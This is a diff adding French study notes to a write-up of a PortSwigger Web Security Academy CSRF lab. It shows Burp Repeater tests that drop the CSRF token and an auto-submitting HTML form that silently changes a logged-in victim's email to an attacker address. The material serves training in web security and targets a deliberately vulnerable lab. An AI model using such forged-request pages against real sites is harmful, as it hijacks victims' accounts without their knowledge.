@@ -161,6 +161,30 @@ This lab's email change functionality is vulnerable to CSRF.
 To solve the lab, use your exploit server to host an HTML page that uses a CSRF attack to change the viewer's email address.
 You can log in to your own account using the following credentials: `wiener:peter`
 #### Solution
+1. Login wiener:peter. Changer son email depuis l'UI pour capturer la requête dans Burp Proxy :
+2. Dans Repeater, confirmer la vulnérabilité en trois envois :
+- Requête originale avec token valide → 302.
+   - Token altéré (csrf=AAA) → `400 "Invalid CSRF token".`
+   - Paramètre csrf entièrement supprimé du body (et longueur recalculée) → `302, email changé.`
+```http
+POST /my-account/change-email
+Content-Type: application/x-www-form-urlencoded
+Cookie: session=<wiener>
+
+email=foo@bar.net&csrf=<token>
+```
+2. Exploit HTML à déposer sur l'exploit server :
+```html
+<html>
+  <body>
+    <form action="https://<lab-id>.web-security-academy.net/my-account/change-email" method="POST">
+      <input type="hidden" name="email" value="pwned@attacker.net">
+    </form>
+    <script>document.forms[0].submit();</script>
+  </body>
+</html>
+```
+3. Exploit server : coller dans **responseBody**, Store, puis Deliver exploit to victim.
 
 ## Mes notes
 - 
